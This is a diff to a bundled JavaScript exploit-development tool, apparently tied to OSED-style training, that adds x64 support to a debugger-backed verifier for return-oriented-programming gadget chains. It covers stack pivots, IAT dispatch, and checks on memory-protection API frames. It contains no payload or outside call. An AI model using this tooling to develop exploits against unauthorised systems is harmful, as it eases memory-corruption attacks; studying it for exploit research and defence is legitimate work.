@@ -7829,8 +7829,11 @@ var osed_bundle = (() => {
   function unknownExpr() {
     return { kind: "unknown" };
   }
-  function memoryExpr(address) {
-    return { kind: "memory", address, confidence: "EXACT" };
+  function memoryExpr(address, width) {
+    return __spreadValues({ kind: "memory", address, confidence: "EXACT" }, width === void 0 ? {} : { width });
+  }
+  function isX64DwordRegister(operand) {
+    return activeArch === "x64" && /^(?:e(?:ax|bx|cx|dx|si|di|bp|sp)|r(?:8|9|1[0-5])d)$/.test(operand.trim().toLowerCase());
   }
   function memoryAddressExpression(text) {
     const match = text.toLowerCase().match(/\[\s*([a-z][a-z0-9]{1,3})(?:\s*([+-])\s*(0x[0-9a-f]+|\d+))?\s*\]/);
@@ -8035,7 +8038,7 @@ var osed_bundle = (() => {
           reads: addressRegisters,
           writes: [left.register],
           memoryReads: [right.text],
-          registerEffects: { [left.register]: address ? memoryExpr(address) : unknownExpr() },
+          registerEffects: { [left.register]: address ? memoryExpr(address, isX64DwordRegister(instruction.operands[0]) ? 4 : void 0) : unknownExpr() },
           evidence: [`MOV ${left.register}, ${right.text}`]
         };
       }
@@ -8477,6 +8480,18 @@ var osed_bundle = (() => {
   }
   function fromRuleResult(instruction, index, result3, supported) {
     var _a, _b;
+    const registerEffects = __spreadValues({}, result3.registerEffects);
+    if (activeArch === "x64") {
+      for (const operand of instruction.operands) {
+        if (!isX64DwordRegister(operand)) continue;
+        const register2 = registerOperand(operand, activeArch);
+        if (!register2 || !((_a = result3.writes) == null ? void 0 : _a.includes(register2))) continue;
+        const effect = registerEffects[register2];
+        if ((effect == null ? void 0 : effect.kind) !== "constant" && !((effect == null ? void 0 : effect.kind) === "memory" && effect.width === 4)) {
+          registerEffects[register2] = unknownExpr();
+        }
+      }
+    }
     return {
       schemaVersion: SEMANTIC_SCHEMA_VERSION,
       instructionIndex: index,
@@ -8488,7 +8503,7 @@ var osed_bundle = (() => {
       memoryReads: buildSemanticField({ exact: result3.memoryReads }, result3.evidence),
       memoryWrites: buildSemanticField({ exact: result3.memoryWrites }, result3.evidence),
       flowEffects: buildSemanticField({ exact: result3.flowEffects }, result3.evidence),
-      registerEffects: (_a = result3.registerEffects) != null ? _a : {},
+      registerEffects,
       registerEffectsUnknown: false,
       evidence: (_b = result3.evidence) != null ? _b : [],
       supported
@@ -8601,11 +8616,11 @@ var osed_bundle = (() => {
       return expr;
     }
     if (expr.kind === "memory") {
-      return {
+      return __spreadValues({
         kind: "memory",
         address: substituteExpr(expr.address, state, target),
         confidence: expr.confidence
-      };
+      }, expr.width === void 0 ? {} : { width: expr.width });
     }
     const baseExpr = expr.base === "self" ? target ? state[target] : unknownExpr2() : expr.base === "none" ? { kind: "affine", base: "none", offset: { kind: "constant", value: 0 } } : state[expr.base];
     if (!baseExpr) {
@@ -8761,9 +8776,8 @@ var osed_bundle = (() => {
 
   // src/rop/proof/predictor.ts
   var DWORD_MODULUS = BigInt(4294967296);
-  function uint32Add(value, delta) {
-    const sum = (value + BigInt(delta)) % DWORD_MODULUS;
-    return sum >= BigInt(0) ? sum : sum + DWORD_MODULUS;
+  function pointerAdd(value, delta, pointerSize) {
+    return BigInt.asUintN(pointerSize * 8, value + BigInt(delta));
   }
   function addressKey(address) {
     return address.toString(16);
@@ -8782,9 +8796,9 @@ var osed_bundle = (() => {
       instructions: gadget.instructions.map((instruction) => instruction.normalizedText || instruction.originalText)
     };
   }
-  function descriptorFromLive(address, instructions) {
+  function descriptorFromLive(address, instructions, pointerSize) {
     const sequence = sequenceFromLiveHit({ address, mnemonic: instructions.join(" ; ") });
-    const semantic = composeSemanticSequence(sequence);
+    const semantic = composeSemanticSequence(sequence, archForPointerSize(pointerSize));
     return {
       address,
       semantic,
@@ -8796,27 +8810,28 @@ var osed_bundle = (() => {
     const flow = semantic.summary.flowEffects.values;
     return !flow.unknown && flow.conservative.size === 0 && flow.exact.size > 0;
   }
-  function normalizeChain(input, adapter) {
+  function normalizeChain(input, adapter, pointerSize) {
     if (Array.isArray(input.chain)) {
       return { steps: input.chain.map((step) => __spreadValues({}, step)), live: /* @__PURE__ */ new Map(), incompleteReasons: [] };
     }
-    const parsed = parseManualChain(input.chain);
+    const parsed = parseManualChain(input.chain, pointerSize);
     const live = /* @__PURE__ */ new Map();
     const incompleteReasons = [];
     const steps = parsed.map((step, index) => {
-      if (step.value === void 0) return step;
-      const address = BigInt(step.value >>> 0);
+      var _a;
+      if (step.value === void 0 && step.valueBig === void 0) return step;
+      const address = (_a = step.valueBig) != null ? _a : BigInt(step.value >>> 0);
       const matches = gadgetsAt(input.corpus, address);
       if (matches.length === 1) {
         return { kind: "gadget", address, comment: `manual gadget ${index}` };
       }
       if (matches.length > 1) {
-        incompleteReasons.push(`manual DWORD ${index} at 0x${address.toString(16)} is ambiguous in the corpus`);
+        incompleteReasons.push(`manual word ${index} at 0x${address.toString(16)} is ambiguous in the corpus`);
         return step;
       }
       const disassembly = adapter.disassemble(address, 16);
       if (disassembly.ok && disassembly.value.instructions.length > 0) {
-        const descriptor = descriptorFromLive(address, disassembly.value.instructions);
+        const descriptor = descriptorFromLive(address, disassembly.value.instructions, pointerSize);
         if (hasExactFlow2(descriptor.semantic)) {
           live.set(addressKey(address), descriptor);
           return { kind: "gadget", address, comment: `manual live gadget ${index}` };
@@ -8832,17 +8847,17 @@ var osed_bundle = (() => {
     if (matches.length === 1) return descriptorFromGadget(matches[0], step.address);
     return live.get(addressKey(step.address));
   }
-  function proofExpression(expr, targetRegister) {
+  function proofExpression(expr, targetRegister, pointerSize) {
     if (expr.kind === "unknown") return { kind: "unknown", reason: `unknown ${targetRegister} transform` };
-    if (expr.kind === "constant") return { kind: "constant", value: BigInt(expr.value >>> 0) };
+    if (expr.kind === "constant") return Number.isSafeInteger(expr.value) ? { kind: "constant", value: BigInt.asUintN(pointerSize * 8, BigInt(expr.value)) } : { kind: "unknown", reason: `${targetRegister} constant exceeds exact numeric precision` };
     if (expr.kind === "memory") {
-      return { kind: "memory-dword", address: proofExpression(expr.address, targetRegister) };
+      return __spreadValues({ kind: "memory-dword", address: proofExpression(expr.address, targetRegister, pointerSize) }, expr.width === void 0 ? {} : { width: expr.width });
     }
     if (expr.offset.kind !== "constant") {
       return { kind: "unknown", reason: `${targetRegister} has a register-dependent offset` };
     }
     if (expr.base === "none") {
-      return { kind: "constant", value: uint32Add(BigInt(0), expr.offset.value) };
+      return { kind: "constant", value: pointerAdd(BigInt(0), expr.offset.value, pointerSize) };
     }
     const register2 = expr.base === "self" ? targetRegister : expr.base;
     return expr.offset.value === 0 ? { kind: "register", register: register2, checkpoint: "before" } : { kind: "register-offset", register: register2, checkpoint: "before", offset: expr.offset.value };
@@ -8850,10 +8865,11 @@ var osed_bundle = (() => {
   function isIdentityExpression(expression, register2) {
     return expression.kind === "register" && expression.register === register2 && expression.checkpoint === "before";
   }
-  function transitionAssertions(semantic) {
+  function transitionAssertions(semantic, pointerSize) {
+    const stack = pointerSize === 8 ? "rsp" : "esp";
     const assertions = [];
     for (const [register2, transform] of Object.entries(semantic.summary.registerTransforms)) {
-      const expected = proofExpression(transform, register2);
+      const expected = proofExpression(transform, register2, pointerSize);
       if (isIdentityExpression(expected, register2)) continue;
       const exact = expected.kind !== "unknown";
       assertions.push({
@@ -8861,12 +8877,12 @@ var osed_bundle = (() => {
         expected,
         confidence: exact ? "EXACT" : "UNKNOWN",
         evidence: semantic.instructionSemantics.flatMap((entry) => entry.evidence),
-        required: register2 === "esp" || exact
+        required: register2 === stack || exact
       });
     }
     return assertions.sort((left, right) => {
-      if (left.subject === "ESP") return -1;
-      if (right.subject === "ESP") return 1;
+      if (left.subject === stack.toUpperCase()) return -1;
+      if (right.subject === stack.toUpperCase()) return 1;
       return left.subject.localeCompare(right.subject);
     });
   }
@@ -8880,7 +8896,7 @@ var osed_bundle = (() => {
   function capability(descriptor, kind) {
     return descriptor.capabilities.find((entry) => entry.kind === kind);
   }
-  function combineSemantics(first, second) {
+  function combineSemantics(first, second, pointerSize) {
     const sequence = __spreadProps(__spreadValues({}, first.semantic.instructionSequence), {
       id: `${first.semantic.instructionSequence.id}+${second.semantic.instructionSequence.id}`,
       originalText: `${first.semantic.instructionSequence.originalText} ; ${second.semantic.instructionSequence.originalText}`,
@@ -8889,36 +8905,46 @@ var osed_bundle = (() => {
         ...second.semantic.instructionSequence.instructions
       ]
     });
-    return composeSemanticSequence(sequence);
+    return composeSemanticSequence(sequence, archForPointerSize(pointerSize));
   }
-  function memoryReadTarget(descriptor, register2) {
+  function memoryReadTarget(descriptor, register2, pointerSize) {
     const transform = descriptor.semantic.summary.registerTransforms[register2];
     if (!transform || transform.kind !== "memory") return void 0;
-    const address = proofExpression(transform.address, register2);
-    return address.kind === "unknown" ? void 0 : { kind: "memory-dword", address };
+    const address = proofExpression(transform.address, register2, pointerSize);
+    return address.kind === "unknown" ? void 0 : __spreadValues({
+      kind: "memory-dword",
+      address
+    }, transform.width === void 0 ? {} : { width: transform.width });
   }
-  function pivotTarget(descriptor) {
+  function pivotTarget(descriptor, pointerSize) {
     const flow = descriptor.semantic.summary.flowEffects.values;
     if (flow.unknown || !flow.exact.has("RETURN")) return void 0;
-    const espTransform = descriptor.semantic.summary.registerTransforms.esp;
-    const finalEsp = proofExpression(espTransform, "esp");
+    const stack = pointerSize === 8 ? "rsp" : "esp";
+    const espTransform = descriptor.semantic.summary.registerTransforms[stack];
+    const finalEsp = proofExpression(espTransform, stack, pointerSize);
     if (finalEsp.kind !== "register" && finalEsp.kind !== "register-offset") return void 0;
-    if (finalEsp.register === "esp") return void 0;
+    if (finalEsp.register === stack) return void 0;
     const last = descriptor.semantic.instructionSemantics[descriptor.semantic.instructionSemantics.length - 1];
     if (!last || last.stackDelta.values.unknown || last.stackDelta.values.exact.size !== 1) return void 0;
     const returnDelta = [...last.stackDelta.values.exact][0];
     const targetAddress = finalEsp.kind === "register" ? { kind: "register-offset", register: finalEsp.register, checkpoint: "before", offset: -returnDelta } : finalEsp.offset === returnDelta ? { kind: "register", register: finalEsp.register, checkpoint: "before" } : { kind: "register-offset", register: finalEsp.register, checkpoint: "before", offset: finalEsp.offset - returnDelta };
     return {
       target: { kind: "memory-dword", address: targetAddress },
-      assertions: transitionAssertions(descriptor.semantic)
+      assertions: transitionAssertions(descriptor.semantic, pointerSize)
     };
   }
   function semanticIncomplete(descriptor) {
     return descriptor.semantic.summary.flowEffects.values.unknown || descriptor.semantic.summary.stackDelta.values.unknown || descriptor.semantic.instructionSemantics.some((entry) => !entry.supported);
   }
   function buildProofPlan(input, adapter) {
-    var _a, _b;
-    const normalized = normalizeChain(input, adapter);
+    var _a, _b, _c;
+    const snapshot = adapter.readRegisters();
+    if (input.pointerSize !== void 0 && snapshot.pointerSize !== void 0 && input.pointerSize !== snapshot.pointerSize) {
+      throw new Error("Proof input pointer size does not match the debugger target.");
+    }
+    const pointerSize = (_a = input.pointerSize) != null ? _a : snapshot.pointerSize;
+    if (pointerSize === void 0) throw new Error("Proof target pointer size is unavailable.");
+    const normalized = normalizeChain(input, adapter, pointerSize);
     const incompleteReasons = [...normalized.incompleteReasons];
     const descriptors = normalized.steps.map((step, stepIndex) => ({ stepIndex, descriptor: descriptorFor(step, input.corpus, normalized.live) })).filter((entry) => entry.descriptor !== void 0);
     const checkpoints = [];
@@ -8942,28 +8968,28 @@ var osed_bundle = (() => {
         incompleteReasons.push(`gadget at 0x${descriptor.address.toString(16)} has unknown semantics`);
       }
       const next = descriptors[position + 1];
-      const memoryRead = (_a = capability(descriptor, "MEMORY_READ")) != null ? _a : capability(descriptor, "LOAD_MEMORY");
+      const memoryRead = (_b = capability(descriptor, "MEMORY_READ")) != null ? _b : capability(descriptor, "LOAD_MEMORY");
       const dispatch = next ? capability(next.descriptor, "DISPATCH_JMP_REGISTER") : void 0;
       if (next && (memoryRead == null ? void 0 : memoryRead.register) && (dispatch == null ? void 0 : dispatch.register) === memoryRead.register) {
-        const target = memoryReadTarget(descriptor, memoryRead.register);
+        const target = memoryReadTarget(descriptor, memoryRead.register, pointerSize);
         if (!target) {
           incompleteReasons.push(`IAT dispatch at 0x${descriptor.address.toString(16)} has an unresolved memory target`);
           break;
         }
-        const combined = combineSemantics(descriptor, next.descriptor);
+        const combined = combineSemantics(descriptor, next.descriptor, pointerSize);
         checkpoints.push({
           id: checkpoints.length,
           stepIndex: next.stepIndex,
-          label: `${(_b = input.api) != null ? _b : "resolved"} API entry`,
+          label: `${(_c = input.api) != null ? _c : "resolved"} API entry`,
           target,
-          assertions: transitionAssertions(combined),
+          assertions: transitionAssertions(combined, pointerSize),
           provenance: provenance(descriptor, next.descriptor),
           dynamic: true
         });
         position += 1;
         continue;
       }
-      const pivot = pivotTarget(descriptor);
+      const pivot = pivotTarget(descriptor, pointerSize);
       if (pivot) {
         if (next) {
           targetOverride = pivot.target;
@@ -8981,58 +9007,64 @@ var osed_bundle = (() => {
         }
         continue;
       }
-      incoming = transitionAssertions(descriptor.semantic);
+      incoming = transitionAssertions(descriptor.semantic, pointerSize);
     }
     return {
       steps: normalized.steps,
       checkpoints,
       api: input.api,
+      pointerSize,
       incompleteReasons
     };
   }
 
   // src/rop/proof/comparator.ts
-  function resolveProofExpression(expression, before, after, adapter) {
-    return evaluate(expression, { before, after, adapter });
+  function resolveProofExpression(expression, before, after, adapter, pointerSize) {
+    if (before.pointerSize !== void 0 && before.pointerSize !== pointerSize || after.pointerSize !== void 0 && after.pointerSize !== pointerSize) {
+      return { ok: false, reason: "proof register width differs from the target" };
+    }
+    return evaluate(expression, { before, after, adapter, pointerSize });
   }
   function registerValue(snapshot, register2) {
     const normalized = register2.toLowerCase();
-    if (normalized === "eip") return snapshot.eip;
-    if (normalized === "esp") return snapshot.esp;
+    if (normalized === "eip" || normalized === "rip") return snapshot.eip;
+    if (normalized === "esp" || normalized === "rsp") return snapshot.esp;
     return snapshot.registers[normalized];
   }
-  function dwordLittleEndian(bytes) {
-    return BigInt(bytes[0]) | BigInt(bytes[1]) << BigInt(8) | BigInt(bytes[2]) << BigInt(16) | BigInt(bytes[3]) << BigInt(24);
+  function wordLittleEndian(bytes) {
+    return bytes.reduce((value, byte, index) => value | BigInt(byte) << BigInt(index * 8), BigInt(0));
   }
   function evaluate(expression, context) {
+    var _a;
     switch (expression.kind) {
       case "constant":
-        return { ok: true, value: BigInt.asUintN(32, expression.value) };
+        return { ok: true, value: BigInt.asUintN(context.pointerSize * 8, expression.value) };
       case "register": {
         const snapshot = expression.checkpoint === "before" ? context.before : context.after;
         const value = registerValue(snapshot, expression.register);
-        return value === void 0 ? { ok: false, reason: `register ${expression.register} is unavailable` } : { ok: true, value: BigInt.asUintN(32, value) };
+        return value === void 0 ? { ok: false, reason: `register ${expression.register} is unavailable` } : { ok: true, value: BigInt.asUintN(context.pointerSize * 8, value) };
       }
       case "register-offset": {
         const value = registerValue(context.before, expression.register);
-        return value === void 0 ? { ok: false, reason: `register ${expression.register} is unavailable` } : { ok: true, value: uint32Add(value, expression.offset) };
+        return value === void 0 ? { ok: false, reason: `register ${expression.register} is unavailable` } : { ok: true, value: BigInt.asUintN(context.pointerSize * 8, value + BigInt(expression.offset)) };
       }
       case "memory-dword": {
         const address = evaluate(expression.address, context);
         if (!address.ok) return address;
-        const bytes = context.adapter.readMemory(address.value, 4);
+        const width = (_a = expression.width) != null ? _a : context.pointerSize;
+        const bytes = context.adapter.readMemory(address.value, width);
         if (!bytes.ok) return { ok: false, reason: bytes.error.message };
-        if (bytes.value.length !== 4) {
-          return { ok: false, reason: `expected 4 memory bytes, observed ${bytes.value.length}` };
+        if (bytes.value.length !== width) {
+          return { ok: false, reason: `expected ${width} memory bytes, observed ${bytes.value.length}` };
         }
-        return { ok: true, value: dwordLittleEndian(bytes.value) };
+        return { ok: true, value: wordLittleEndian(bytes.value) };
       }
       case "sum": {
         let value = BigInt(0);
         for (const term of expression.terms) {
           const evaluated = evaluate(term, context);
           if (!evaluated.ok) return evaluated;
-          value = BigInt.asUintN(32, value + evaluated.value);
+          value = BigInt.asUintN(context.pointerSize * 8, value + evaluated.value);
         }
         return { ok: true, value };
       }
@@ -9041,18 +9073,19 @@ var osed_bundle = (() => {
         return { ok: false, reason: expression.reason };
     }
   }
-  function formatExpression(expression) {
+  function formatExpression(expression, pointerSize) {
+    var _a;
     switch (expression.kind) {
       case "constant":
-        return `0x${BigInt.asUintN(32, expression.value).toString(16).padStart(8, "0")}`;
+        return `0x${BigInt.asUintN(pointerSize * 8, expression.value).toString(16).padStart(pointerSize * 2, "0")}`;
       case "register":
         return `${expression.register.toUpperCase()}@${expression.checkpoint}`;
       case "register-offset":
         return `${expression.register.toUpperCase()}@before${expression.offset >= 0 ? "+" : ""}${expression.offset}`;
       case "memory-dword":
-        return `DWORD[${formatExpression(expression.address)}]`;
+        return `${((_a = expression.width) != null ? _a : pointerSize) === 8 ? "QWORD" : "DWORD"}[${formatExpression(expression.address, pointerSize)}]`;
       case "sum":
-        return expression.terms.map(formatExpression).join(" + ");
+        return expression.terms.map((term) => formatExpression(term, pointerSize)).join(" + ");
       case "deferred":
         return `deferred: ${expression.reason}`;
       case "unknown":
@@ -9062,19 +9095,26 @@ var osed_bundle = (() => {
   function observedExpression(subject) {
     return { kind: "register", register: subject.toLowerCase(), checkpoint: "after" };
   }
-  function signedDifference(observed, expected) {
-    return Number(BigInt.asIntN(32, observed - expected));
+  function signedDifference(observed, expected, pointerSize) {
+    return Number(BigInt.asIntN(pointerSize * 8, observed - expected));
   }
   function compareCheckpoint(input, adapter) {
-    var _a;
+    var _a, _b, _c;
     const current = adapter.readRegisters();
-    const context = { before: input.previous, after: current, adapter };
+    const pointerSize = (_b = (_a = input.pointerSize) != null ? _a : current.pointerSize) != null ? _b : input.previous.pointerSize;
+    if (pointerSize === void 0) throw new Error("Proof target pointer size is unavailable.");
+    if (input.previous.pointerSize !== void 0 && input.previous.pointerSize !== pointerSize || current.pointerSize !== void 0 && current.pointerSize !== pointerSize) {
+      throw new Error("Proof register width differs from the target.");
+    }
+    const instructionPointer = pointerSize === 8 ? "RIP" : "EIP";
+    const stackPointer3 = pointerSize === 8 ? "RSP" : "ESP";
+    const context = { before: input.previous, after: current, adapter, pointerSize };
     const assertions = [];
-    const target = input.resolvedTarget === void 0 ? evaluate(input.checkpoint.target, context) : { ok: true, value: BigInt.asUintN(32, input.resolvedTarget) };
+    const target = input.resolvedTarget === void 0 ? evaluate(input.checkpoint.target, context) : { ok: true, value: BigInt.asUintN(pointerSize * 8, input.resolvedTarget) };
     if (!target.ok) {
       assertions.push({
-        subject: "EIP",
-        expectedExpression: formatExpression(input.checkpoint.target),
+        subject: instructionPointer,
+        expectedExpression: formatExpression(input.checkpoint.target, pointerSize),
         observedValue: current.eip,
         status: "UNVERIFIED",
         confidence: "UNKNOWN",
@@ -9090,12 +9130,12 @@ var osed_bundle = (() => {
         reason: `Checkpoint target could not be resolved: ${target.reason}`
       };
     }
-    const expectedEip = BigInt.asUintN(32, target.value);
-    const observedEip = BigInt.asUintN(32, current.eip);
+    const expectedEip = BigInt.asUintN(pointerSize * 8, target.value);
+    const observedEip = BigInt.asUintN(pointerSize * 8, current.eip);
     if (expectedEip !== observedEip) {
       assertions.push({
-        subject: "EIP",
-        expectedExpression: formatExpression(input.checkpoint.target),
+        subject: instructionPointer,
+        expectedExpression: formatExpression(input.checkpoint.target, pointerSize),
         expectedValue: expectedEip,
         observedValue: observedEip,
         status: "FAILED",
@@ -9109,12 +9149,12 @@ var osed_bundle = (() => {
         outcome: "UNEXPECTED_STOP",
         registers: current,
         assertions,
-        reason: `Expected EIP 0x${expectedEip.toString(16)}, observed 0x${observedEip.toString(16)}; checkpoint not advanced.`
+        reason: `Expected ${instructionPointer} 0x${expectedEip.toString(16)}, observed 0x${observedEip.toString(16)}; checkpoint not advanced.`
       };
     }
     assertions.push({
-      subject: "EIP",
-      expectedExpression: formatExpression(input.checkpoint.target),
+      subject: instructionPointer,
+      expectedExpression: formatExpression(input.checkpoint.target, pointerSize),
       expectedValue: expectedEip,
       observedValue: observedEip,
       status: "VERIFIED",
@@ -9125,13 +9165,13 @@ var osed_bundle = (() => {
     let unverified = false;
     for (const template of input.checkpoint.assertions) {
       const expected = evaluate(template.expected, context);
-      const observed = evaluate((_a = template.observed) != null ? _a : observedExpression(template.subject), context);
+      const observed = evaluate((_c = template.observed) != null ? _c : observedExpression(template.subject), context);
       const cannotVerify = template.confidence !== "EXACT" || !expected.ok || !observed.ok;
       if (cannotVerify) {
         const reason = template.confidence !== "EXACT" ? `assertion confidence is ${template.confidence}` : !expected.ok ? expected.reason : !observed.ok ? observed.reason : "assertion is not exact";
         assertions.push({
           subject: template.subject,
-          expectedExpression: formatExpression(template.expected),
+          expectedExpression: formatExpression(template.expected, pointerSize),
           expectedValue: expected.ok ? expected.value : void 0,
           observedValue: observed.ok ? observed.value : void 0,
           status: "UNVERIFIED",
@@ -9143,16 +9183,16 @@ var osed_bundle = (() => {
         continue;
       }
       if (expected.value !== observed.value) {
-        const differenceBytes = template.subject.toUpperCase() === "ESP" ? signedDifference(observed.value, expected.value) : void 0;
+        const differenceBytes = template.subject.toUpperCase() === stackPointer3 ? signedDifference(observed.value, expected.value, pointerSize) : void 0;
         assertions.push({
           subject: template.subject,
-          expectedExpression: formatExpression(template.expected),
+          expectedExpression: formatExpression(template.expected, pointerSize),
           expectedValue: expected.value,
           observedValue: observed.value,
           status: "FAILED",
           confidence: template.confidence,
           evidence: [...template.evidence],
-          reason: differenceBytes === void 0 ? "observed value differs from prediction" : `ESP differs by ${differenceBytes >= 0 ? "+" : ""}${differenceBytes} bytes`,
+          reason: differenceBytes === void 0 ? "observed value differs from prediction" : `${stackPointer3} differs by ${differenceBytes >= 0 ? "+" : ""}${differenceBytes} bytes`,
           differenceBytes
         });
         return {
@@ -9166,7 +9206,7 @@ var osed_bundle = (() => {
       }
       assertions.push({
         subject: template.subject,
-        expectedExpression: formatExpression(template.expected),
+        expectedExpression: formatExpression(template.expected, pointerSize),
         expectedValue: expected.value,
         observedValue: observed.value,
         status: "VERIFIED",
@@ -9408,18 +9448,19 @@ var osed_bundle = (() => {
   }
 
   // src/rop/proof/store.ts
-  function hex323(value) {
-    return value === void 0 ? void 0 : `0x${BigInt.asUintN(32, value).toString(16).padStart(8, "0")}`;
+  function hexWord2(value, pointerSize) {
+    return value === void 0 ? void 0 : `0x${BigInt.asUintN(pointerSize * 8, value).toString(16).padStart(pointerSize * 2, "0")}`;
   }
-  function jsonSafe(value) {
-    if (typeof value === "bigint") return hex323(value);
-    if (Array.isArray(value)) return value.map(jsonSafe);
+  function jsonSafe(value, pointerSize) {
+    if (typeof value === "bigint") return hexWord2(value, pointerSize);
+    if (Array.isArray(value)) return value.map((entry) => jsonSafe(entry, pointerSize));
     if (value && typeof value === "object") {
-      return Object.fromEntries(Object.entries(value).map(([key2, entry]) => [key2, jsonSafe(entry)]));
+      return Object.fromEntries(Object.entries(value).map(([key2, entry]) => [key2, jsonSafe(entry, pointerSize)]));
     }
     return value;
   }
   function serializeProofRecord(session) {
+    const pointerSize = session.baselineFingerprint.pointerSize;
     return {
       schemaVersion: PROOF_RECORD_SCHEMA_VERSION,
       sessionId: session.id,
@@ -9438,14 +9479,14 @@ var osed_bundle = (() => {
         assertions: observation2.assertions.map((assertion) => ({
           subject: assertion.subject,
           expectedExpression: assertion.expectedExpression,
-          expectedValue: hex323(assertion.expectedValue),
-          observedValue: hex323(assertion.observedValue),
+          expectedValue: hexWord2(assertion.expectedValue, pointerSize),
+          observedValue: hexWord2(assertion.observedValue, pointerSize),
           status: assertion.status,
           reason: assertion.reason,
           differenceBytes: assertion.differenceBytes
         }))
       })),
-      events: session.events.map((event) => __spreadProps(__spreadValues({}, event), { detail: jsonSafe(event.detail) }))
+      events: session.events.map((event) => __spreadProps(__spreadValues({}, event), { detail: jsonSafe(event.detail, pointerSize) }))
     };
   }
   function renderProofMarkdown(record) {
@@ -9523,16 +9564,31 @@ var osed_bundle = (() => {
   function uint32le(bytes, offset = 0) {
     return BigInt(bytes[offset]) | BigInt(bytes[offset + 1]) << BigInt(8) | BigInt(bytes[offset + 2]) << BigInt(16) | BigInt(bytes[offset + 3]) << BigInt(24);
   }
+  function wordLe(bytes) {
+    return bytes.reduce((value, byte, index) => value | BigInt(byte) << BigInt(index * 8), BigInt(0));
+  }
   function register(snapshot, name) {
     const normalized = name.toLowerCase();
-    if (normalized === "eip") return snapshot.eip;
-    if (normalized === "esp") return snapshot.esp;
+    if (normalized === "eip" || normalized === "rip") return snapshot.eip;
+    if (normalized === "esp" || normalized === "rsp") return snapshot.esp;
     return snapshot.registers[normalized];
   }
   function captureStdcallFrame(api, esp, adapter) {
     const argumentCount = SUPPORTED_ARGUMENT_COUNTS[api];
     if (argumentCount === void 0) {
       return { status: "UNVERIFIED", api, esp, arguments: [], rawBytes: new Uint8Array(), reason: `unsupported API ${api}` };
+    }
+    const registers = adapter.readRegisters();
+    if (registers.pointerSize === 8) {
+      const arguments64 = ["rcx", "rdx", "r8", "r9"].map((name) => register(registers, name));
+      if (arguments64.some((value) => value === void 0)) {
+        return { status: "UNVERIFIED", api, esp, arguments: [], rawBytes: new Uint8Array(), reason: "x64 API argument registers are unavailable" };
+      }
+      const read2 = adapter.readMemory(esp, 40);
+      if (!read2.ok || read2.value.length !== 40) {
+        return { status: "UNVERIFIED", api, esp, arguments: [], rawBytes: read2.ok ? read2.value : new Uint8Array(), reason: read2.ok ? `runtime frame read returned ${read2.value.length} of 40 bytes` : read2.error.message };
+      }
+      return { status: "VERIFIED", api, esp, returnAddress: wordLe(read2.value.slice(0, 8)), arguments: arguments64, rawBytes: read2.value, reason: "runtime x64 API frame and argument registers captured" };
     }
     const length = (argumentCount + 1) * 4;
     const read = adapter.readMemory(esp, length);
@@ -9576,8 +9632,9 @@ var osed_bundle = (() => {
       return __spreadProps(__spreadValues({}, baseResult), { reason: `unsupported API ${request.api}` });
     }
     if (frame.arguments.length < 4) return __spreadProps(__spreadValues({}, baseResult), { reason: "runtime frame is incomplete" });
-    const returnValue = register(returnObservation, "eax");
-    if (returnValue === void 0) return __spreadProps(__spreadValues({}, baseResult), { reason: "EAX return value is unavailable" });
+    const returnRegister = returnObservation.pointerSize === 8 ? "rax" : "eax";
+    const returnValue = register(returnObservation, returnRegister);
+    if (returnValue === void 0) return __spreadProps(__spreadValues({}, baseResult), { reason: `${returnRegister.toUpperCase()} return value is unavailable` });
     if (returnValue === BigInt(0)) {
       return __spreadProps(__spreadValues({}, baseResult), { status: "FAILED", returnValue, reason: `${request.api} returned failure` });
     }
@@ -9587,8 +9644,9 @@ var osed_bundle = (() => {
       return __spreadProps(__spreadValues({}, baseResult), { status: "FAILED", returnValue, rangeBase, rangeSize, reason: "protected range has zero size" });
     }
     const rangeEnd = rangeBase + rangeSize;
-    if (rangeBase >= DWORD_LIMIT || rangeEnd > DWORD_LIMIT || rangeEnd <= rangeBase) {
-      return __spreadProps(__spreadValues({}, baseResult), { status: "FAILED", returnValue, rangeBase, rangeSize, reason: "protected range overflows x86 address space" });
+    const limit = returnObservation.pointerSize === 8 ? BigInt(1) << BigInt(64) : DWORD_LIMIT;
+    if (rangeBase >= limit || rangeEnd > limit || rangeEnd <= rangeBase) {
+      return __spreadProps(__spreadValues({}, baseResult), { status: "FAILED", returnValue, rangeBase, rangeSize, reason: "protected range overflows target address space" });
     }
     const protections = [];
     let cursor = rangeBase;
@@ -9658,10 +9716,20 @@ var osed_bundle = (() => {
         throw new Error(`Found ${orphans.length} orphaned rop.prove breakpoint(s). Run rop.prove({action:"cancel", orphans:true}).`);
       }
       const baselineFingerprint = captureProofFingerprint(fingerprintScope(input.plan), this.adapter);
-      if (baselineFingerprint.architecture !== "x86" || baselineFingerprint.pointerSize !== 4) {
-        throw new Error("rop.prove v1 requires an x86 target with a four-byte pointer size.");
+      if (baselineFingerprint.architecture !== "x86" && baselineFingerprint.architecture !== "x64") {
+        throw new Error("rop.prove requires an x86 or x64 target.");
+      }
+      if (baselineFingerprint.pointerSize !== (baselineFingerprint.architecture === "x64" ? 8 : 4)) {
+        throw new Error("Proof target architecture and pointer size disagree.");
+      }
+      if (input.plan.pointerSize !== void 0 && input.plan.pointerSize !== baselineFingerprint.pointerSize) {
+        throw new Error("Proof plan pointer size does not match the target.");
       }
       if (input.plan.checkpoints.length === 0) throw new Error("The proof plan has no checkpoints.");
+      const current = this.adapter.readRegisters();
+      if (current.pointerSize !== void 0 && current.pointerSize !== baselineFingerprint.pointerSize) {
+        throw new Error("Proof register width does not match the target.");
+      }
       sessionCounter += 1;
       const sessionId = (_a = input.sessionId) != null ? _a : `proof-${Date.now().toString(36)}-${sessionCounter}`;
       const nonce = (_b = input.nonce) != null ? _b : `${Date.now().toString(36)}-${sessionCounter}`;
@@ -9681,12 +9749,11 @@ var osed_bundle = (() => {
       };
       this.store.add(session);
       this.store.appendEvent(session, "session-started", { mode: input.mode, nonce });
-      const current = this.adapter.readRegisters();
       this.priorRegisters.set(session.id, current);
       const first = input.plan.checkpoints[0];
-      const target = resolveProofExpression(first.target, current, current, this.adapter);
+      const target = resolveProofExpression(first.target, current, current, this.adapter, baselineFingerprint.pointerSize);
       if (target.ok && target.value === current.eip) {
-        const observation2 = compareCheckpoint({ checkpoint: first, previous: current, resolvedTarget: target.value }, this.adapter);
+        const observation2 = compareCheckpoint({ checkpoint: first, previous: current, resolvedTarget: target.value, pointerSize: baselineFingerprint.pointerSize }, this.adapter);
         session.observations.push(observation2);
         session.checkpointIndex = 1;
         this.store.appendEvent(session, "checkpoint-observed", { checkpointId: first.id, outcome: observation2.outcome });
@@ -9718,11 +9785,12 @@ var osed_bundle = (() => {
